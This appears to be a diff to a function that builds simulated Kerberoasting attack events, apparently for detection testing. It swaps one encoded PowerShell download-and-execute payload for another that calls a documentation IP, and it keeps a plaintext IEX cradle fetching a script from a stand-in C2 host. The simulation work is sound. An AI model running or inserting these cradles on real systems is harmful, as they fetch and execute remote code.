@@ -5731,7 +5731,7 @@ export function kerberoastingScenarioEvents() {
   const dcIp = "10.10.40.10";
   const c2Ip = "203.0.113.120";
   // The hidden PowerShell the attacker runs through xp_cmdshell: IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.120/a.ps1')
-  const encPayload = "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AOQAxAC4AMgA0ADMALgA4ADUALgAxADEANwAvAGEALgBwAHMAMQAnACkA";
+  const encPayload = "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgAxADIAMAAvAGEALgBwAHMAMQAnACkA";
   const pvCradle = `IEX (New-Object Net.WebClient).DownloadString('http://${c2Ip}/pv.ps1')`;
 
   // Twelve service accounts with an SPN (user-account SPN owners: machine accounts have long random keys and are not Kerberoasted).
